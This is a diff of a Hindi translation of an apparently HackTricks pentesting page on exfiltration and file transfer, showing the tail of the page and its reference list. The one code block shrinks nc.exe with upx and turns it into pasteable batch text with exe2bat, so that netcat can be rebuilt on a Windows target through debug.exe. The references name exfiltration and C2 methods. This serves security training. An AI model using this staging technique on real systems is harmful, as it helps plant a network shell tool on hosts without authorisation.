-`debug.exe` प्रोग्राम न केवल binaries का निरीक्षण करने देता है, बल्कि उनमें से **hex के आधार पर उन्हें फिर से बनाने की क्षमता** भी रखता है। इसका मतलब है कि binary का hex देने पर `debug.exe` binary फ़ाइल बना सकता है। हालांकि, यह ध्यान रखना ज़रूरी है कि debug.exe की **सीमा 64 kb तक के आकार वाली फ़ाइलों को assemble करने की है**।<sup>[[1]](#references)</sup>
+`debug.exe` प्रोग्राम न केवल बाइनरी का निरीक्षण करने की अनुमति देता है, बल्कि इसमें **हेक्स से उन्हें फिर से बनाने की क्षमता** भी है। इसका अर्थ है कि बाइनरी का हेक्स प्रदान करके, `debug.exe` बाइनरी फ़ाइल बना सकता है। हालांकि, यह ध्यान रखना महत्वपूर्ण है कि debug.exe की **64 kb तक के आकार वाली फ़ाइलों को असेंबल करने की सीमा** है।<sup>[[1]](#references)</sup>
 
 ```bash
 # Reduce the size
@@ -630,23 +654,24 @@ upx -9 nc.exe
 wine exe2bat.exe nc.exe nc.txt
 ```
 
-फिर टेक्स्ट को windows-shell में कॉपी-पेस्ट करें और `nc.exe` नाम की एक फ़ाइल बन जाएगी।
+फिर टेक्स्ट को windows-shell में कॉपी-पेस्ट करें और nc.exe नाम की एक फ़ाइल बन जाएगी।
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
-- [1] [Windows में फ़ाइलें ट्रांसफ़र करना](https://chryzsh.gitbooks.io/pentestbook/content/transfering_files_to_windows.html)
+- [1] [Windows में फ़ाइलें स्थानांतरित करना](https://chryzsh.gitbooks.io/pentestbook/content/transfering_files_to_windows.html)
 - [2] [Google Public DNS - DNS-over-HTTPS (DoH)](https://developers.google.com/speed/public-dns/docs/doh)
-- [3] [Rclone `crypt` backend](https://rclone.org/crypt/)
+- [3] [Rclone `crypt` बैकएंड](https://rclone.org/crypt/)
 - [4] [goshs](https://github.com/patrickhener/goshs)
-- [5] [C2 के रूप में Discord और पीछे छूटे cached evidence](https://www.pentestpartners.com/security-blog/discord-as-a-c2-and-the-cached-evidence-left-behind/)
-- [6] [Discord Webhooks – Webhook निष्पादित करना](https://discord.com/developers/docs/resources/webhook#execute-webhook)
-- [7] [Discord Forensic Suite (cache parser)](https://github.com/jwdfir/discord_cache_parser)
-- [8] [presigned URLs का उपयोग करके objects अपलोड करना - Amazon S3](https://docs.aws.amazon.com/AmazonS3/latest/userguide/PresignedUrlUploadObject.html)
-- [9] [QUIC-Exfil: Data Exfiltration Attacks करने के लिए QUIC के Server Preferred Address Feature का शोषण](https://arxiv.org/abs/2505.05292)
+- [5] [C2 के रूप में Discord और पीछे छूटे कैश किए गए साक्ष्य](https://www.pentestpartners.com/security-blog/discord-as-a-c2-and-the-cached-evidence-left-behind/)
+- [6] [Discord Webhooks – Webhook निष्पादित करें](https://discord.com/developers/docs/resources/webhook#execute-webhook)
+- [7] [Discord Forensic Suite (कैश पार्सर)](https://github.com/jwdfir/discord_cache_parser)
+- [8] [प्रीसाइन किए गए URLs के साथ ऑब्जेक्ट अपलोड करना - Amazon S3](https://docs.aws.amazon.com/AmazonS3/latest/userguide/PresignedUrlUploadObject.html)
+- [9] [QUIC-Exfil: डेटा एक्सफ़िल्ट्रेशन हमले करने के लिए QUIC की Server Preferred Address सुविधा का दोहन](https://arxiv.org/abs/2505.05292)
 - [10] [Put Blob (REST API) - Azure Storage](https://learn.microsoft.com/en-us/rest/api/storageservices/put-blob)
 - [11] [Rclone दस्तावेज़](https://rclone.org/docs/#configuration-encryption)
-- [12] [RubyHack – RubyGems और RubyDoc की जाँच](https://www.rubyhack.ai/)
-- [13] [JFrog Security Research – GemStuffer विश्लेषण](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
+- [12] [RubyHack – RubyGems और RubyDoc की जांच](https://www.rubyhack.ai/)
+- [13] [JFrog Security Research – GemStuffer का विश्लेषण](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
 - [14] [RubyGems.org API – gem और webhook विधियाँ](https://guides.rubygems.org/rubygems-org-api/)
+- [15] [Bitdefender – 3AM ने यूरोपीय स्कूलों पर हमला किया](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
 
 {{#include ../banners/hacktricks-training.md}}
